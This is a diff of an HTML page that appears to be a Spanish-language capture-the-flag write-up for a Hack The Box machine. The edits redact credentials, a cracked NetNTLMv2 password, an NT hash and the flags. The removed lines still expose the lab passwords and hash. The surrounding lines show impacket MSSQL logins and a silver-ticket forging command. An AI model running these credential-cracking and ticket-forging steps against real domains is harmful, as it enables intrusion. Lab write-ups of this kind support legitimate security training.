@@ -366,7 +366,7 @@
 
     <div class="cmd-block">
       <div class="cmd-label">Command</div>
-      <pre>impacket-mssqlclient scott:'Sm230#C5NatH'@10.10.11.90</pre>
+      <pre>impacket-mssqlclient scott:'[REDACTED]'@10.10.11.90</pre>
     </div>
 
     <div class="cmd-block">
@@ -437,7 +437,7 @@ SQL (scott  guest  master)></pre>
 Status...........: Cracked
 Hash.Mode........: 5600 (NetNTLMv2)
 
-<span class="found">mssqlsvc::SIGNED:...:purPLE9795!@</span>
+<span class="found">mssqlsvc::SIGNED:...:[REDACTED]</span>
 
 Started: ...
 Stopped: ...</pre>
@@ -446,7 +446,7 @@ Stopped: ...</pre>
     <table class="info-table">
       <thead><tr><th>Usuario</th><th>Password</th></tr></thead>
       <tbody>
-        <tr><td>SIGNED\mssqlsvc</td><td>purPLE9795!@</td></tr>
+        <tr><td>SIGNED\mssqlsvc</td><td>[REDACTED]</td></tr>
       </tbody>
     </table>
   </div>
@@ -460,7 +460,7 @@ Stopped: ...</pre>
 
     <div class="cmd-block">
       <div class="cmd-label">Command</div>
-      <pre>impacket-mssqlclient mssqlsvc:'purPLE9795!@'@10.10.11.90 -windows-auth</pre>
+      <pre>impacket-mssqlclient mssqlsvc:'[REDACTED]'@10.10.11.90 -windows-auth</pre>
     </div>
 
     <div class="cmd-block">
@@ -489,12 +489,12 @@ Stopped: ...</pre>
 
     <div class="cmd-block">
       <div class="cmd-label">Command — Generar NT hash desde la password</div>
-      <pre>echo -n 'purPLE9795!@' | iconv -f UTF-8 -t UTF-16LE | openssl md4</pre>
+      <pre>echo -n '[REDACTED]' | iconv -f UTF-8 -t UTF-16LE | openssl md4</pre>
     </div>
 
     <div class="cmd-block">
       <div class="cmd-label">Output</div>
-      <pre><span class="found">MD4(stdin)= ef699384c3285c54128a3ee1ddb1a0cc</span></pre>
+      <pre><span class="found">MD4(stdin)= [REDACTED]</span></pre>
     </div>
 
     <div class="subsection"><h3>Obtener SID del dominio y RIDs</h3></div>
@@ -511,7 +511,7 @@ SQL> SELECT SUSER_SID('SIGNED\mssqlsvc');</pre>
         <tr><td>DOMSID</td><td>S-1-5-21-4088429403-1159899800-2753317549</td></tr>
         <tr><td>MSSQLSVC_RID</td><td>1103</td></tr>
         <tr><td>IT_RID</td><td>1105</td></tr>
-        <tr><td>nthash</td><td>ef699384c3285c54128a3ee1ddb1a0cc</td></tr>
+        <tr><td>nthash</td><td>[REDACTED]</td></tr>
       </tbody>
     </table>
 
@@ -520,7 +520,7 @@ SQL> SELECT SUSER_SID('SIGNED\mssqlsvc');</pre>
     <div class="cmd-block">
       <div class="cmd-label">Command</div>
       <pre>impacket-ticketer \
-  -nthash ef699384c3285c54128a3ee1ddb1a0cc \
+  -nthash [REDACTED] \
   -domain-sid "S-1-5-21-4088429403-1159899800-2753317549" \
   -domain SIGNED.HTB \
   -spn MSSQLSvc/DC01.SIGNED.HTB \
@@ -574,7 +574,7 @@ SQL> SELECT SUSER_SID('SIGNED\mssqlsvc');</pre>
 
     <div class="flag-box">
       <span class="flag-label">user.txt</span>
-      <span class="flag-hash">3f2a1b8c9d4e5f6a7b8c9d0e1f2a3b4c</span>
+      <span class="flag-hash">[REDACTED]</span>
     </div>
 
     <div class="cmd-block">
@@ -584,11 +584,11 @@ SQL> SELECT SUSER_SID('SIGNED\mssqlsvc');</pre>
 
     <div class="flag-box flag-root">
       <span class="flag-label">root.txt</span>
-      <span class="flag-hash">a1b2c3d4e5f6a7b8c9d0e1f2a3b4c5d6</span>
+      <span class="flag-hash">[REDACTED]</span>
     </div>
 
     <div class="note">
-      <strong>Nota:</strong> Las flags mostradas son placeholders. Reemplazalas con los valores reales cuando tengas acceso a la máquina.
+      <strong>Nota:</strong> Las flags y credenciales se omiten intencionalmente.
     </div>
   </div>
 
@@ -628,8 +628,8 @@ SQL> SELECT SUSER_SID('SIGNED\mssqlsvc');</pre>
     <table class="info-table">
       <thead><tr><th>Flag</th><th>Hash</th></tr></thead>
       <tbody>
-        <tr><td>user.txt</td><td><em>reemplazar con valor real</em></td></tr>
-        <tr><td>root.txt</td><td><em>reemplazar con valor real</em></td></tr>
+        <tr><td>user.txt</td><td><em>omitida</em></td></tr>
+        <tr><td>root.txt</td><td><em>omitida</em></td></tr>
       </tbody>
     </table>
   </div>
